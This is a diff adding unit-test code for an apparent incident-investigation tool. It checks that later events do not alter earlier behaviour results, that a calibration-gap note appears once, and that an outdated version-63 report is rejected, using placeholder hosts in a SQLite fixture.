+        def _run_with_future(add_future: bool):
+            tmp = tempfile.mkdtemp()
+            self.addCleanup(shutil.rmtree, tmp, True)
+            ed = Path(tmp) / "entities"
+            ed.mkdir(parents=True)
+            dbp = ed / "mapper.db"
+            con = sqlite3.connect(dbp)
+            con.executescript(mapper_store.SCHEMA)
+            t_cut = 1700270000.0
+            b_cut = int(t_cut // 60) * 60
+            run_id = "seeds/01_i/raw/win__sec"
+            with con:
+                for i in range(1, 7):
+                    bp = b_cut - i * 300
+                    con.execute("INSERT INTO ent_bin VALUES (?, '', 'host', 'srv01.example', ?, 2)", (run_id, bp))
+                    con.execute("INSERT INTO co_bin VALUES ('db01.example', 'srv01.example', ?, '', ?, 2)", (run_id, bp))
+                    con.execute("INSERT INTO dir_bin VALUES ('wkstn01.example', 'srv01.example', 'conn', ?, '', ?, 2)", (run_id, bp))
+                    con.execute("INSERT INTO kind_bin VALUES (?, '', ?, ?, 2)", (run_id, "sig_A" if i > 3 else "sig_B", bp))
+                if add_future:
+                    for j in range(1, 20):
+                        bf = b_cut + j * 60
+                        con.execute("INSERT INTO ent_bin VALUES (?, '', 'host', 'srv01.example', ?, 500)", (run_id, bf))
+                        con.execute("INSERT INTO co_bin VALUES ('db01.example', 'srv01.example', ?, '', ?, 500)", (run_id, bf))
+                        con.execute("INSERT INTO dir_bin VALUES ('srv01.example', 'db01.example', 'conn', ?, '', ?, 500)", (run_id, bf))
+                        con.execute("INSERT INTO kind_bin VALUES (?, '', 'sig_B', ?, 500)", (run_id, bf))
+                        con.execute("INSERT INTO kind_bin VALUES (?, '', 'sig_A', ?, 500)", (run_id, bf + 60))
+            con.close()
+            ev_m = {
+                "anchor_id": "I1",
+                "observations": [
+                    {"obs_id": "I1", "kind": "logon", "subject_typ": "host", "subject_val": "srv01.example",
+                     "target_typ": "host", "target_val": "db01.example", "host": "db01.example",
+                     "source": "win · sec", "time_kind": "point", "t0": t_cut, "t1": t_cut + 300.0,
+                     "outcome": temporal.OUTCOME_EFFECT, "summary": "conn"},
+                ],
+                "aliases": [], "links": [],
+                "inference": {"hypotheses": {}, "paths": [], "post_reset_uses": [], "search_incomplete": False},
+            }
+            return behaviour.build_behaviour_and_hypotheses(
+                ed, {}, {"steps": [], "context": [], "creds": []}, ev_m,
+                {"episodes": [{"id": "E1", "t": t_cut, "t1": t_cut + 300.0, "key_entities": ["srv01.example"],
+                               "hosts": ["db01.example"], "kind_sigs": ["sig_B"]}]},
+            )
+
+        out_base = _run_with_future(False)
+        out_fut = _run_with_future(True)
+        self.assertEqual(out_base["behaviour"], out_fut["behaviour"],
+                         "future events after cut MUST NOT change role, sequence, rate, or behaviour before cut!")
+
+        # (4) Calibration gap explicitly recorded once in Scope and in ev_explanation, no probability language
+        cal = behaviour.CALIBRATION_NOTE.lower()
+        self.assertIn("not calibrated", cal)
+        self.assertIn("gap", cal)
+        self.assertNotIn("calibrated probability", cal)
+        scope_items = incident.scope({"period": [1700260000.0, 1700270000.0], "series": {}}, {"steps": [], "context": [], "creds": []})
+        cal_rows = [(k, v) for k, v in scope_items if "calibration" in k.lower()]
+        self.assertEqual(len(cal_rows), 1, f"Calibration gap must appear once in Scope: {cal_rows}")
+        self.assertIn("not calibrated", cal_rows[0][1].lower())
+        self.assertIn("gap", cal_rows[0][1].lower())
+        for e in out_base["explanations"]:
+            self.assertIn("not calibrated", e["calibration_note"].lower())
+            self.assertIn("gap", e["calibration_note"].lower())
+
+        # REPORT_VERSION >= 64 rejects stored v63 report
+        self.assertGreaterEqual(incident.REPORT_VERSION, 64)
+        tmp_v63 = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp_v63, True)
+        inv_v63 = Path(tmp_v63) / "v63"
+        ed_v63 = inv_v63 / "entities"
+        ed_v63.mkdir(parents=True)
+        (ed_v63 / "incident_report.html").write_text(
+            '<!doctype html><meta name="voyager-report" content="63"><title>Old</title>' + (" " * 600) + "</html>",
+            encoding="utf-8",
+        )
+        self.assertFalse(wb._report_is_valid_current(inv_v63, incident.REPORT_VERSION))
+
 
 if __name__ == "__main__":
     unittest.main()
